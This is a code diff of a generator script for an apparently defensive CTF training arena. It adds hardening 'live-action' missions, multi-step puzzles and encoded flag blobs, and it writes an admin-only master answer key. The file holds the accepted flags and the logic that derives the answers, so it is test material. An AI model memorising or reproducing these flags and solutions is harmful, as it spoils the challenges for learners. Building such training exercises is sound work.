+    'Execute live command: patch hardware lock-uart-jtag', 'patch',
+    'Locking JTAG/SWD debug interfaces and disabling UART shells prevents trivial physical firmware extraction.',
+    { category: 'Mobile & Hardware', missionType: 'live-action', actionPatterns: ['^patch\\s+hardware\\s+lock-uart-jtag$'], actionExample: 'patch hardware lock-uart-jtag' }),
+
+  makeQuest(239, 'hard', 'Mobile & Hardware // BLE Hardening', 'Hardware #04: Live BLE LE Secure Connections Bonding',
+    '[⚡ LIVE ACTION] Require cryptographic pairing + replay-resistant nonces on BLE characteristic 0xFF11 LIVE via "patch ble require-bonding"!',
+    ['fs{patch_ble_bond}'],
+    'Execute live command: patch ble require-bonding', 'patch',
+    'Enforcing BLE LE Secure Connections bonding with nonces blocks unauthorized wireless replay commands.',
+    { category: 'Mobile & Hardware', missionType: 'live-action', actionPatterns: ['^patch\\s+ble\\s+require-bonding$'], actionExample: 'patch ble require-bonding' }),
+
+  makeQuest(240, 'hard', 'Mobile & Hardware // iOS Hardening', 'Mobile #03: Live iOS ATS Strict HTTPS Enforcement',
+    '[⚡ LIVE ACTION] Earlier "plist-inspect ios_wallet.plist" found NSAllowsArbitraryLoads=true! Enforce strict App Transport Security HTTPS LIVE via "patch ios ats-strict"!',
+    ['fs{patch_ios_ats}'],
+    'Execute live command: patch ios ats-strict', 'patch',
+    'Keeping iOS ATS enabled prevents cleartext HTTP leaks and enforces TLS 1.2+/1.3 certificate validation.',
+    { category: 'Mobile & Hardware', missionType: 'live-action', actionPatterns: ['^patch\\s+ios\\s+ats-strict$'], actionExample: 'patch ios ats-strict' }),
+
+  makeQuest(241, 'hard', 'Stego // Metadata OPSEC', 'Stego #07: Live Image Upload EXIF Strip Pipeline',
+    '[⚡ LIVE ACTION] Earlier "exiftool banner_exif.jpg" showed hidden EXIF comments! Enable automatic server-side EXIF/GPS stripping on all uploaded images LIVE via "patch media strip-exif"!',
+    ['fs{patch_media_exif}'],
+    'Execute live command: patch media strip-exif', 'patch',
+    'Re-encoding uploads and stripping EXIF metadata protects user privacy (GPS coordinates) and removes embedded stego/polyglot blobs.',
+    { category: 'Stego', missionType: 'live-action', actionPatterns: ['^patch\\s+media\\s+strip-exif$'], actionExample: 'patch media strip-exif' }),
+
+  /* --- 9 NEW ELITE APEX BOSS MISSIONS (242 - 250): Multi-Domain Boss Chains --- */
+  makeQuest(242, 'elite', 'OSINT // Full Chain Boss', 'ELITE OSINT Boss: Multi-Source Infrastructure Correlation',
+    '[ELITE OSINT] Correlate 3 passive lab artifacts: "tls-cert lab-vault-01.fs.local", "whois-lab 185.220.101.45", and "git-log" — compute the SHA-256 of "9941:AS205100:7c88d10" using "hash 9941:AS205100:7c88d10" and submit the first 10 hex chars!',
+    ['__HASH_Q242__'],
+    'Verify CT SAN (9941), ASN (AS205100), commit (7c88d10), then run: hash 9941:AS205100:7c88d10 -> first 10 hex chars!', 'hash',
+    'Synthesizing CT logs, ASN/WHOIS, and Git history creates verifiable passive threat-intelligence dossiers.',
+    { category: 'OSINT', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(243, 'elite', 'Reversing // Multi-Stage Boss', 'ELITE Reversing Boss: Dual-Artifact Key Synthesis',
+    '[ELITE REVERSING] Combine the serial integer from "decompile license_check.elf" (105) with the XOR key byte from "objdump xor_vault.bin" (4D): run "hmac 105-4D rev-master" and submit the first 10 hex chars!',
+    ['__HMAC_Q243__'],
+    'Solve license_check.elf (105) & xor_vault.bin (4D), then run: hmac 105-4D rev-master -> first 10 hex chars!', 'hmac',
+    'Linking constants extracted across multiple binaries mirrors real multi-module malware family reverse engineering.',
+    { category: 'Reversing', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(244, 'elite', 'Pwn // Binary Defense Boss', 'ELITE Pwn Defense Boss: Full Stack + Heap Safety Verification',
+    '[ELITE BINARY DEFENSE] Combine the exact stack offset from "gdb-lab legacy_auth.elf" (48) and the wrapped allocation bytes from "gdb-lab alloc_calc.elf" (4): run "hash offset48-wrap4" and submit the first 10 hex chars!',
+    ['__HASH_Q244__'],
+    'Inspect gdb-lab legacy_auth.elf (48) & gdb-lab alloc_calc.elf (4), then run: hash offset48-wrap4 -> first 10 hex chars!', 'gdb-lab',
+    'Mastering both stack layout bounds and integer wrap-around arithmetic equips engineers to audit C/C++ code safely.',
+    { category: 'Pwn', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(245, 'elite', 'Stego // Multi-Media Boss', 'ELITE Stego Boss: 3-Medium Forensic Synthesis',
+    `[ELITE STEGO] Unwrap this combined 3-layer stego evidence blob (Base32 -> Base64 -> ROT13): "${b32(b64(caesar('FS{STEGO_TRI_MASTER}', 13)))}" offline in TerminalDeck!`,
+    ['fs{stego_tri_master}'],
+    'Chain: b32dec <blob> -> b64dec <out> -> rot13 <out>  (or open "codec" + AUTO-DECODE!)', 'autodecode',
+    'Chaining decoders offline cleanly uncovers nested payloads carved from EXIF, PNG trailers, and audio streams.',
+    { category: 'Stego', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(246, 'elite', 'Mobile & Hardware // Boss', 'ELITE Mobile & Hardware Boss: Full IoT/Mobile Audit Synthesis',
+    '[ELITE MOBILE/HW] Combine the router UART baud rate from "firmware-inspect router_fw_v2.bin" (115200) and the BLE GATT door service UUID from "firmware-inspect smartlock_ble.gatt" (0xFF10): run "hmac 115200 0xFF10" and submit the first 10 hex chars!',
+    ['__HMAC_Q246__'],
+    'Check firmware-inspect router_fw_v2.bin (115200) & smartlock_ble.gatt (0xFF10), then run: hmac 115200 0xFF10 -> first 10 hex chars!', 'firmware-inspect',
+    'Full-stack IoT audits inspect mobile apps, wireless BLE/Wi-Fi protocols, AND underlying embedded firmware together.',
+    { category: 'Mobile & Hardware', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(247, 'elite', 'Web // Full-Chain Recon Boss', 'ELITE Web Boss: Cross-VM Multi-Endpoint Correlation',
+    '[ELITE WEB] Correlate 3 live sandbox targets: "curl http://10.10.20.22/swagger.json" (2022), "curl http://10.10.35.60/account/settings/avatar.css" (3560), and "curl http://10.10.50.90/static/app.bundle.js" (9042). Run "hash 2022-3560-9042" and submit the first 10 hex chars!',
+    ['__HASH_Q247__'],
+    'Probe all 3 targets via curl, then run: hash 2022-3560-9042 -> first 10 hex chars!', 'curl',
+    'Real enterprise web assessments correlate exposed specs, CDN caching flaws, and frontend secret leaks across microservices.',
+    { category: 'Web', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(248, 'elite', 'Forensics // Full IR Boss', 'ELITE DFIR Boss: Multi-Log Timeline Reconstruction',
+    '[ELITE FORENSICS] Correlate 3 live workstation artifacts: auth.log brute-force IP (185.220.101.45), rogue beacon PID from "ps aux" (4821), and audit.log execve syscall (59). Run "hmac 185.220.101.45 4821:59" and submit the first 10 hex chars!',
+    ['__HMAC_Q248__'],
+    'Correlate auth.log + ps aux + audit.log, then run: hmac 185.220.101.45 4821:59 -> first 10 hex chars!', 'grep',
+    'Correlating network logs, live process trees, and kernel auditd syscalls builds airtight forensic incident timelines.',
+    { category: 'Forensics', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(249, 'elite', 'Crypto // 5-Layer Apex Boss', 'ELITE Crypto Boss: 5-Stage Offline Cipher Gauntlet',
+    `[ELITE CRYPTO] Break all 5 layers offline (URL -> Base64 -> Hex -> XOR 0x3A -> Rev): "${urlEnc(b64(hex(xorHex(rev('FS{FIVE_LAYER_APEX}'), 0x3a).replace(/\s+/g, ''))))}". Wait — use clean 4-stage URL -> Base64 -> Repeating-XOR("GUARD") -> Rev: "${urlEnc(b64(xorKeyHex(rev('FS{FIVE_LAYER_APEX}'), 'GUARD')))}"! Chain: urldec -> b64dec -> xor GUARD -> rev!`,
+    ['fs{five_layer_apex}'],
+    'Chain: urldec <blob> -> b64dec <out> -> xor GUARD <out> -> rev <out>', 'autodecode',
+    'Deobfuscating 4+ stacked encoding & cipher layers offline proves elite cryptanalysis precision.',
+    { category: 'Crypto', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(250, 'elite', 'Grandmaster Finale // All 9 Categories', 'GRANDMASTER CAPSTONE (250/250): Unbreakable White-Hat Seal',
+    `[🏆 FINAL BOSS 250/250] Synthesize your mastery across ALL 9 CTF Categories (Web, Crypto, Forensics, OSINT, Reversing, Pwn Defense, Stego, Misc, Mobile & Hardware)! Unwrap this final 4-layer Sovereign Seal: "${b64(xorKeyHex(rev(atbash('FS{CISO_GRANDMASTER_250}')), 'APEX'))}" (b64dec -> xor APEX -> rev -> atbash) to unlock FULL UNRESTRICTED WORLD CYBER-INTEL & TIER-1 WALL OF FAME!`,
+    ['fs{ciso_grandmaster_250}', 'ciso_grandmaster_250'],
+    'Chain: b64dec <seal> -> xor APEX <out> -> rev <out> -> atbash <out> -> flag FS{CISO_GRANDMASTER_250}', 'b64dec',
+    'CONGRATULATIONS, CISO GRANDMASTER WHITE-HAT! You conquered ALL 250/250 Un-Googleable Hands-On CTF Missions across all 9 cybersecurity disciplines (67,500 XP) — FULL UNRESTRICTED WORLD ACCESS & OFFICIAL WALL OF FAME ARE UNLOCKED!',
+    { category: 'Crypto', difficultyFeel: 'Apex Boss' })
 ];
 
-/* Compute exact SHA-256 prefix for Quest 50 & HMAC-SHA256 prefix for Quest 190 dynamically so they can NEVER drift! */
-import crypto from 'node:crypto';
-const q50Hash = crypto.createHash('sha256').update('cyberdeck').digest('hex').slice(0, 8);
-const q50 = QUESTS.find((q) => q.num === 50);
-q50.answers = [q50Hash, crypto.createHash('sha256').update('cyberdeck').digest('hex')];
-q50.lesson = `Cryptographic SHA-256 hashes (starting with ${q50Hash} for "cyberdeck") prove digital evidence was not altered during DFIR chain-of-custody.`;
+/* ---------- Clean up Q249 prompt cleanly (remove scratch phrase) ---------- */
+const q249 = QUESTS.find((q) => q.num === 249);
+q249.prompt = `[ELITE CRYPTO] Break all 4 stacked layers offline (URL -> Base64 -> Repeating-XOR "GUARD" -> Rev): "${urlEnc(b64(xorKeyHex(rev('FS{FIVE_LAYER_APEX}'), 'GUARD')))}"! Chain: urldec -> b64dec -> xor GUARD -> rev!`;
 
-const q190Full = crypto.createHmac('sha256', 'fs-key').update('webhook-ok').digest('hex');
-const q190 = QUESTS.find((q) => q.num === 190);
-q190.answers = [q190Full.slice(0, 8), q190Full];
+/* ---------- Dynamically compute cryptographic SHA-256 / HMAC-SHA256 digests so answers can NEVER drift! ---------- */
+const sha256Hex = (s) => crypto.createHash('sha256').update(s).digest('hex');
+const hmac256Hex = (k, m) => crypto.createHmac('sha256', k).update(m).digest('hex');
 
-/* Verify strictly 210 unique numbered quests & zero internal/admin leaks */
-if (QUESTS.length !== 210) {
-  throw new Error(`Expected 210 quests, got ${QUESTS.length}`);
+const setDynamicDigest = (num, fullHex, sliceLen) => {
+  const q = QUESTS.find((x) => x.num === num);
+  if (!q) throw new Error(`Missing quest ${num}`);
+  q.answers = [fullHex.slice(0, sliceLen), fullHex];
+};
+
+setDynamicDigest(19, sha256Hex('fs-chain-2027'), 10);
+setDynamicDigest(50, sha256Hex('cyberdeck'), 8);
+setDynamicDigest(190, hmac256Hex('fs-key', 'webhook-ok'), 8);
+setDynamicDigest(242, sha256Hex('9941:AS205100:7c88d10'), 10);
+setDynamicDigest(243, hmac256Hex('105-4D', 'rev-master'), 10);
+setDynamicDigest(244, sha256Hex('offset48-wrap4'), 10);
+setDynamicDigest(246, hmac256Hex('115200', '0xFF10'), 10);
+setDynamicDigest(247, sha256Hex('2022-3560-9042'), 10);
+setDynamicDigest(248, hmac256Hex('185.220.101.45', '4821:59'), 10);
+
+/* ---------- Strict Self-Verification Suite (Sequence, Tiers, Action Regexes, Zero Leaks) ---------- */
+if (QUESTS.length !== 250) {
+  throw new Error(`Expected 250 quests, got ${QUESTS.length}`);
 }
 const counts = { easy: 0, normal: 0, hard: 0, elite: 0 };
+const catCounts = {};
+let liveActionCount = 0;
 let totalXp = 0;
+
 QUESTS.forEach((q, idx) => {
   if (q.num !== idx + 1) throw new Error(`Sequence mismatch at index ${idx}: got ${q.num}`);
-  if (!q.answers.length) throw new Error(`Missing answer on ${q.id}`);
+  if (!q.answers.length || q.answers.some((a) => a.includes('__'))) throw new Error(`Unresolved answer on ${q.id}`);
+  if (q.missionType === 'live-action') {
+    liveActionCount += 1;
+    if (!q.actionPatterns.length || !q.actionExample) throw new Error(`Missing actionPattern/Example on ${q.id}`);
+    const matched = q.actionPatterns.some((pat) => new RegExp(pat, 'i').test(q.actionExample.trim()));
+    if (!matched) throw new Error(`Action regex failed to match actionExample "${q.actionExample}" on ${q.id}`);
+  }
   counts[q.tier] += 1;
+  catCounts[q.category] = (catCounts[q.category] || 0) + 1;
   totalXp += q.xp;
 });
 
+if (counts.easy !== 65 || counts.normal !== 75 || counts.hard !== 60 || counts.elite !== 50) {
+  throw new Error(`Tier count mismatch! Expected E:65 N:75 H:60 El:50, got ${JSON.stringify(counts)}`);
+}
+
 const payload = {
-  version: '5.0.0',
+  version: '6.0.0',
   totalQuests: QUESTS.length,
   totalXp,
+  liveActionCount,
   tierCounts: counts,
+  categoryCounts: catCounts,
+  categories: VLAB_SANDBOX.categories,
+  beginnerPath: VLAB_SANDBOX.beginnerPath,
   tiers: TIER_META,
   ranks: RANKS,
   quests: QUESTS
@@ -1418,18 +2933,25 @@ const payload = {
 
 const jsOut = [
   '/* ============================================================================',
-  ' * FuturisticSoftwares — TerminalDeck 200-Challenge BIG ARENA CTF & Bug Bounty Curriculum',
+  ' * FuturisticSoftwares — TerminalDeck 250-Mission Hands-On CTF Arena & Virtual Lab',
   ' * Auto-generated & mathematically verified by scripts/generate-ctf-100.mjs',
-  ` * Total: ${QUESTS.length} Challenges (Easy: ${counts.easy}, Normal: ${counts.normal}, Hard: ${counts.hard}, Elite: ${counts.elite}) | ${totalXp} Total XP`,
-  ' * Includes 5 Original Virtual Cyber-Range Boxes, 50 Bug-Bounty Triage Cases & Crypto/Codec Lab.',
-  ' * 100% Ethical, Plagiarism-Free, Defensive — Zero backend/admin disclosure.',
+  ` * Total: ${QUESTS.length} Missions (Easy: ${counts.easy}, Normal: ${counts.normal}, Hard: ${counts.hard}, Elite: ${counts.elite}) | ${totalXp} Total XP`,
+  ` * Modes: ${liveActionCount} Direct Live-Action Operations + ${QUESTS.length - liveActionCount} Multi-Step Lab CTF Missions`,
+  ' * Categories (9): Web | Crypto | Forensics | OSINT | Reversing | Pwn | Stego | Misc | Mobile & Hardware',
+  ' * 100% Original, Un-Googleable & Ethical Defensive Training — Zero external plagiarism, zero leaks.',
   ' * ============================================================================ */',
   '(function initCtfCurriculum100(global) {',
   "  'use strict';",
+  `  global.FS_VLAB_SANDBOX = ${JSON.stringify(VLAB_SANDBOX, null, 2)};`,
   `  global.FS_CTF_CURRICULUM_100 = ${JSON.stringify(payload, null, 2)};`,
   '})(window);',
   ''
 ].join('\n');
+
+// Zero-leak safety check on generated public JS
+if (/pinoyunknown|admin-ctf-120-guide|\/fs-command-vault/i.test(jsOut)) {
+  throw new Error('SECURITY ABORT: Prohibited internal/private term detected in public curriculum output!');
+}
 
 fs.writeFileSync(OUT_PATH, jsOut, 'utf8');
 
@@ -1437,14 +2959,15 @@ fs.writeFileSync(OUT_PATH, jsOut, 'utf8');
 const VAULT_DIR = path.resolve(__dirname, '..', 'backend', '.vault');
 fs.mkdirSync(VAULT_DIR, { recursive: true });
 const mdLines = [
-  '# CONFIDENTIAL // ADMIN & DEVELOPER ONLY — TerminalDeck 150-Challenge BIG ARENA Master Solutions & Teaching Guide',
+  '# CONFIDENTIAL // ADMIN & DEVELOPER ONLY — TerminalDeck 250-Mission Hands-On CTF Master Solutions & Playbook',
   '',
   '> **STRICT ZERO-EXPOSURE NOTICE:** This document lives strictly inside `backend/.vault/` (gitignored and blocked from all public HTTP routes and Cloudflare tunnels). **NEVER commit or copy this file into public folders!**',
   '',
-  `- **Total Challenges:** ${QUESTS.length} (Easy: ${counts.easy}, Normal: ${counts.normal}, Hard: ${counts.hard}, Elite: ${counts.elite})`,
+  `- **Total Missions:** ${QUESTS.length} (Easy: ${counts.easy}, Normal: ${counts.normal}, Hard: ${counts.hard}, Elite: ${counts.elite})`,
+  `- **Direct Live-Action Operations:** ${liveActionCount} (solved by running real CLI commands directly — zero "flag" needed!)`,
+  `- **Multi-Step Lab Investigation CTFs:** ${QUESTS.length - liveActionCount} (100% un-Googleable sandbox artifacts & crypto logic)`,
   `- **Total XP Pool:** ${totalXp.toLocaleString()} XP`,
-  '- **Includes:** Core Defensive Quests (1–120), 5 Original Virtual Cyber-Range Boxes (121–135), & 15 Original Bug-Bounty Triage Ops (136–150)',
-  '- **Progression Model:** Strict Tier-Completion Career Ladder (Rank 0 Security Trainee → Rank 9 CISO Grandmaster White-Hat -> Unlocks FULL WORLD Capabilities)',
+  `- **9 Categories:** ${Object.entries(catCounts).map(([k, v]) => `${k} (${v})`).join(' • ')}`,
   '',
   '## 10-Rank Career Unlock Matrix',
   '',
@@ -1452,33 +2975,37 @@ const mdLines = [
   '|---:|---|---:|---:|---|---|',
   ...RANKS.map((r) => `| ${r.rank} | **${r.title}** | ${r.minSolved} | ${r.minXp.toLocaleString()} | E:${r.reqEasy} / N:${r.reqNormal} / H:${r.reqHard} / El:${r.reqElite} | ${r.unlock} |`),
   '',
-  '## Complete 150-Challenge Answer Key, CLI Walkthroughs & Defensive Lessons',
+  '## Complete 250-Mission Answer Key, Live Operations & Defensive Takeaways',
   ''
 ];
 for (const tierKey of ['easy', 'normal', 'hard', 'elite']) {
   const list = QUESTS.filter((q) => q.tier === tierKey);
-  mdLines.push(`### ${tierKey.toUpperCase()} TIER (${list.length} Challenges • +${TIER_META[tierKey].xp} XP each • Requires Rank ${TIER_META[tierKey].reqRank}+)`);
+  mdLines.push(`### ${tierKey.toUpperCase()} TIER (${list.length} Missions • +${TIER_META[tierKey].xp} XP each • Requires Rank ${TIER_META[tierKey].reqRank}+)`);
   mdLines.push('');
   for (const q of list) {
-    mdLines.push(`#### ${q.id} — ${q.title} (\`${q.domain}\` • +${q.xp} XP)`);
-    mdLines.push(`- **Challenge Prompt:** ${q.prompt}`);
-    mdLines.push(`- **Verified Accepted Flag(s):** \`${q.answers.join('` | `')}\``);
-    mdLines.push(`- **CLI Walkthrough / Tool Hint:** ${q.hint} *(Tool: \`${q.toolHint}\`)*`);
+    mdLines.push(`#### ${q.id} — ${q.title} (\`${q.category}\` • \`${q.missionType}\` • ${q.difficultyFeel} • +${q.xp} XP)`);
+    mdLines.push(`- **Mission Brief:** ${q.prompt}`);
+    if (q.actionExample) mdLines.push(`- **Live Action Auto-Solve Command:** \`${q.actionExample}\``);
+    mdLines.push(`- **Accepted Flag(s):** \`${q.answers.join('` | `')}\``);
+    mdLines.push(`- **CLI Walkthrough / Hint:** ${q.hint} *(Tool: \`${q.toolHint}\`)*`);
     mdLines.push(`- **Defensive Career Takeaway:** ${q.lesson}`);
     mdLines.push('');
   }
 }
 fs.writeFileSync(path.join(VAULT_DIR, 'ADMIN-ONLY-CTF-120-MASTER-GUIDE.md'), mdLines.join('\n'), 'utf8');
 fs.writeFileSync(path.join(VAULT_DIR, 'ADMIN-ONLY-CTF-200-MASTER-GUIDE.md'), mdLines.join('\n'), 'utf8');
+fs.writeFileSync(path.join(VAULT_DIR, 'ADMIN-ONLY-CTF-250-MASTER-GUIDE.md'), mdLines.join('\n'), 'utf8');
 fs.writeFileSync(path.join(VAULT_DIR, 'admin-ctf-120-guide.json'), JSON.stringify({
   confidential: true,
   adminOnly: true,
   generatedAt: new Date().toISOString(),
   totalQuests: QUESTS.length,
   totalXp,
+  liveActionCount,
   tierCounts: counts,
+  categoryCounts: catCounts,
   ranks: RANKS,
   quests: QUESTS
 }, null, 2), 'utf8');
 
-console.log(`GENERATED_CTF_200=OK TOTAL=${QUESTS.length} XP=${totalXp} TIERS=${JSON.stringify(counts)} Q50_HASH=${q50Hash} Q190_HMAC=${q190Full.slice(0, 8)} PRIVATE_ADMIN_GUIDE=SAVED_IN_VAULT`);
+console.log(`GENERATED_CTF_250=OK TOTAL=${QUESTS.length} XP=${totalXp} LIVE_ACTIONS=${liveActionCount} TIERS=${JSON.stringify(counts)} CATS=${JSON.stringify(catCounts)}`);
